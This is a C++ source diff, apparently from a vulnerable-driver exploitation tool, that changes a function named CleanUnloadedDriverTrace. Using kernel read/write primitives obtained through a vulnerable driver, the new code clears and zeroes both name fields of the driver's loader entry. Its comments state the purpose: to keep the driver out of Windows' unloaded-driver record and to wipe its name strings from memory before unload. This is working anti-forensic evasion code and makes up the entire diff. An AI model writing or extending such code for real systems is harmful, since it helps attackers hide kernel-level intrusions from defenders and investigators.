@@ -1073,22 +1073,37 @@ static const wchar_t* CleanUnloadedDriverTrace() {
     if (!ReadKernel(object + 8, &deviceObject, sizeof(deviceObject)) || !deviceObject) return L"failed";
     if (!ReadKernel(deviceObject + 8, &driverObject, sizeof(driverObject)) || !driverObject) return L"failed";
     if (!ReadKernel(driverObject + 0x28, &driverSection, sizeof(driverSection)) || !driverSection) return L"failed";
-    UNICODE_STRING baseName{};
+    // KLDR_DATA_TABLE_ENTRY: FullDllName at +0x48, BaseDllName at +0x58.
+    // MiRememberUnloadedDriver skips the MmUnloadedDrivers entry when
+    // BaseDllName.Length == 0; clearing FullDllName too removes the remaining
+    // PsLoadedModuleList name copy, and scrubbing both buffers removes the
+    // pool-resident strings before NtUnloadDriver. MmLastUnloadedDriver stays
+    // unchanged/consistent because no entry is appended.
+    UNICODE_STRING baseName{}, fullName{};
     if (!ReadKernel(driverSection + 0x58, &baseName, sizeof(baseName))) return L"failed";
-    if (!baseName.Length) return L"cleaned";
-    bool match = false;
-    if (baseName.Length < 512 && IsKernelAddress((uint64_t)baseName.Buffer)) {
-        std::vector<wchar_t> wbuf((size_t)baseName.Length / 2 + 1, 0);
-        if (ReadKernel((uint64_t)baseName.Buffer, wbuf.data(), baseName.Length)) {
-            wbuf[baseName.Length / 2] = 0;
-            std::wstring s(wbuf.data());
-            if (s.find(g_vulnServiceName) != std::wstring::npos) match = true;
-        }
-    }
+    if (!ReadKernel(driverSection + 0x48, &fullName, sizeof(fullName))) return L"failed";
+    if (baseName.Length == 0 && fullName.Length == 0) return L"cleaned";
+    auto nameMatches = [&](const UNICODE_STRING& us) -> bool {
+        if (us.Length == 0 || us.Length >= 512 || !IsKernelAddress((uint64_t)us.Buffer)) return false;
+        std::vector<wchar_t> wbuf((size_t)us.Length / 2 + 1, 0);
+        if (!ReadKernel((uint64_t)us.Buffer, wbuf.data(), us.Length)) return false;
+        wbuf[us.Length / 2] = 0;
+        std::wstring s(wbuf.data());
+        return s.find(g_vulnServiceName) != std::wstring::npos;
+    };
+    bool match = nameMatches(baseName) || nameMatches(fullName);
     if (!match) return L"failed";
-    UNICODE_STRING cleared = baseName;
-    cleared.Length = 0;
-    if (!WriteKernel(driverSection + 0x58, &cleared, sizeof(cleared))) return L"failed";
+    auto scrubName = [&](ULONG offset, const UNICODE_STRING& us) -> bool {
+        if (us.Length > 0 && us.Length < 1024 && IsKernelAddress((uint64_t)us.Buffer)) {
+            std::vector<uint8_t> zeros((size_t)us.Length, 0);
+            if (!WriteKernel((uint64_t)us.Buffer, zeros.data(), zeros.size())) return false;
+        }
+        UNICODE_STRING cleared = us;
+        cleared.Length = 0;
+        cleared.MaximumLength = 0;
+        return WriteKernel(driverSection + offset, &cleared, sizeof(cleared));
+    };
+    if (!scrubName(0x48, fullName) || !scrubName(0x58, baseName)) return L"failed";
     return L"cleaned";
 }
 
